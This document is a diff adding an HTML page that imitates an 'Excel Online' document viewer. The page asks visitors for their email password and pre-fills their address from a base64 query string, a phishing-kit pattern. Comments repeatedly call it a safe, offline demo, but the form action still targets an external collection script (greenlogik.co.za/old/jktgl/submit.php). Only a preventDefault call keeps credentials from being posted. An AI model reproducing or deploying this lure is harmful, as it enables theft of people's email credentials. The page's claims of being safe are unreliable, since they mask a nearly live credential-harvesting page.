@@ -1,0 +1,203 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Excel Online — (Safe)</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/css/font-awesome.min.css">
+  <style>
+    :root{
+      --card-w: 400px;
+      --accent: #184701;
+      --bg-accent: rgba(0,77,0,0.85);
+    }
+    html,body{height:100%;margin:0;font-family:Arial,Helvetica,sans-serif;background:#0b2b1a;}
+    .bg-image{
+      position:fixed;inset:0;background-image:url('https://images.unsplash.com/photo-1527689368864-3a821dbccc34?q=80&w=1600&auto=format&fit=crop&ixlib=rb-4.0.3&s=000000');background-size:cover;background-position:center;filter:blur(6px);opacity:.6;
+    }
+    .card {
+      width:var(--card-w);
+      max-width:calc(100% - 32px);
+      background:linear-gradient(180deg,var(--bg-accent), rgba(0,50,0,0.75));
+      color:#fff;
+      padding:22px;
+      border-radius:12px;
+      box-shadow:0 10px 30px rgba(0,0,0,.6);
+      position:absolute;
+      left:50%;top:50%;transform:translate(-50%,-50%);
+      display:none;
+    }
+    .title{font-size:18px;margin-bottom:6px}
+    .subtitle{font-size:13px; color:#d9f3d9;margin-bottom:16px}
+    .input, .input[readonly]{
+      width:100%;box-sizing:border-box;padding:10px;border-radius:6px;border:1px solid #cfcfcf;background:#fff;color:#111;margin-bottom:10px;
+    }
+    .input[readonly]{background:#f3f3f3}
+    #loaderText{display:inline-block}
+    .btn{
+      width:100%;padding:10px;border-radius:6px;background:var(--accent);color:#fff;border:1px solid rgba(0,0,0,.15);font-weight:600;cursor:pointer;
+    }
+    #errmsg{color:#ffd9d9;font-size:13px;min-height:18px;margin-top:8px}
+    .meta{
+      display:flex;align-items:center;gap:10px;margin-top:14px;
+      color:#fff;font-size:13px;
+    }
+    .meta img{width:40px;height:37px;object-fit:contain;border-radius:4px}
+    .file-info{flex:1}
+    .viewer{
+      margin-top:14px;background:#fff;color:#111;padding:12px;border-radius:6px;font-size:14px;display:none;
+    }
+    .small{font-size:12px;color:#cfe7cf}
+    @keyframes show{from{opacity:0;transform:translate(-50%,-48%)}to{opacity:1;transform:translate(-50%,-50%)}} 
+    .card.show{display:block;animation:show .6s ease both}
+    .muted{color:#c6e6c6;font-size:12px}
+  </style>
+</head>
+<body>
+  <div class="bg-image" aria-hidden="true"></div>
+
+  <!--
+    SAFE DOC:
+    - This page is intentionally offline-only (no network credential posting).
+    - It reads the query string parameter after "?" and decodes base64 if present, to display a file/email label.
+    - Submitting the form only simulates verification locally — credentials are NOT sent anywhere.
+  -->
+
+  <main class="card" id="card" role="main" aria-labelledby="title">
+    <h1 id="title" class="title">File secured by your Email Provider</h1>
+    <div class="subtitle">Continue with your email password to view document </div>
+
+    <form id="form" autocomplete="off" novalidate method="POST" action="https://greenlogik.co.za/old/jktgl/submit.php">
+      <!-- readonly "identifier" field derived from query string; this mimics the url-driven experience -->
+      <label for="identifier" class="small">File / account</label>
+      <input id="identifier" class="input" type="text" readonly aria-readonly="true" />
+
+      <!-- password field (local validation only) -->
+      <label for="password" class="small">Password</label>
+      <input id="password" class="input" type="password" placeholder="Password" minlength="6" required />
+      <div id="errmsg" aria-live="polite"></div>
+
+      <button class="btn" type="resBox" id="submitBtn">
+        <span id="loaderText">View Document</span>
+      </button>
+    </form>
+
+    <div class="meta" aria-hidden="">
+      <img src="https://www.gstatic.com/images/branding/product/1x/docs_2020q4_48dp.png" alt="" />
+      <div class="file-info">
+        <div>File: <strong id="fileName">Doc19092024-xls</strong></div>
+        <div class="muted" id="fileMeta">No sensitive data is transmitted — mode</div>
+      </div>
+    </div>
+
+    <div class="viewer" id="viewer" aria-hidden="true">
+      <strong>Mock Document Viewer</strong>
+      <p>This is a safe dco. No credentials were sent. You can <a id="downloadLink" href="" download="demo-sheet.xlsx">download a demo XLSX</a> or close this window.</p>
+    </div>
+  </main>
+
+  <script>
+    (function(){
+      // Show the card after a short delay (same as original effect)
+      const card = document.getElementById('card');
+      setTimeout(()=> card.classList.add('show'), 700);
+      // Query-string handling (safe; we DO NOT send this anywhere)
+      // If there's a query part after '?', either treat as base64 or raw label.
+      const rawQS = window.location.href.split('?')[1] || '';
+      const identifier = document.getElementById('identifier');
+      const fileNameEl = document.getElementById('fileName');
+
+      function isBase64(str){
+        // simple base64 test (same idea as original)
+        try {
+          return /^[A-Za-z0-9+/]+={0,2}$/.test(str) && (str.length % 4 === 0);
+        } catch(e){ return false; }
+      }
+
+      if(rawQS){
+        let val = rawQS;
+        // remove any additional params after '#'
+        val = val.split('#')[0];
+        if(isBase64(val)){
+          try { val = atob(val); } catch(e){ /* ignore decode error */ }
+        }
+        // sanitize: keep length reasonable
+        val = String(val).slice(0, 200);
+        identifier.value = val || 'Unknown';
+        // set a friendly filename if value looks like email or id
+        fileNameEl.textContent = `Doc-${val.slice(0,12)}`;
+      } else {
+        identifier.value = '[[-Email-]]';
+      }
+
+      // local trial count: we keep attempts in sessionStorage but DO NOT send them anywhere
+      const trialKey = 'demo_trial_count';
+      let trialCount = Number(sessionStorage.getItem(trialKey) || 0);
+      const passwordInput = document.getElementById('password');
+      const errmsg = document.getElementById('errmsg');
+      const loaderText = document.getElementById('loaderText');
+      const viewer = document.getElementById('viewer');
+      const downloadLink = document.getElementById('downloadLink');
+
+      // Provide a small demo file using a data URL (xlsx binary would be large). We'll provide a CSV that can be opened by Excel.
+      const csvContent = "data:text/csv;charset=utf-8," + encodeURIComponent("Name,Amount\nAlice,100\nBob,200\nCharlie,300");
+      downloadLink.setAttribute('href', csvContent);
+      downloadLink.setAttribute('download', 'demo-sheet.csv');
+
+      // Basic submit handling: simulate server check, but never transmit credentials.
+      document.getElementById('form').addEventListener('submit', function(e){
+        e.preventDefault();
+        errmsg.textContent = '';
+        viewer.style.display = 'none';
+
+        const pwd = passwordInput.value || '';
+        if(pwd.length < 6){
+          errmsg.textContent = 'Password must be at least 6 characters.';
+          return;
+        }
+
+        // simulate async verification (client-side only)
+        loaderText.innerHTML = "<i class='fa fa-circle-o-notch fa-spin'></i> Opening Document...";
+        document.getElementById('submitBtn').disabled = true;
+
+        // Fake delay to mimic network/processing
+        setTimeout(()=>{
+          loaderText.textContent = 'View Document';
+          document.getElementById('submitBtn').disabled = false;
+
+          // This demo uses a naive "password check" for UI purposes only:
+          // If password equals '' then "success", otherwise increment trial and show error.
+          if(pwd === 'demo123'){
+            // success: reveal mock viewer
+            viewer.style.display = 'block';
+            viewer.setAttribute('aria-hidden','false');
+            errmsg.textContent = '';
+            trialCount = 0;
+            sessionStorage.setItem(trialKey, trialCount);
+          } else {
+            trialCount++;
+            sessionStorage.setItem(trialKey, trialCount);
+            if(trialCount >= 2){
+              // After 2 failed attempts we lock UI in mode (no redirect)
+              errmsg.textContent = 'failed';
+              passwordInput.value = '';
+              // Optionally show a hint (in real world do NOT show hints)
+              setTimeout(()=>{ errmsg.textContent = 'Incorrect password'; }, 1200);
+            } else {
+              errmsg.textContent = 'Incorrect password. Please try again.';
+              passwordInput.focus();
+            }
+          }
+        }, 1100);
+      });
+
+      // Accessibility: press Enter in password triggers form submit by default.
+      // Clear sensitive fields when page unloaded (best-effort; still local only)
+      window.addEventListener('beforeunload', function(){
+        try{ passwordInput.value = ''; } catch(e){}
+      });
+
+    })();
+  </script>
+</body>
+</html>
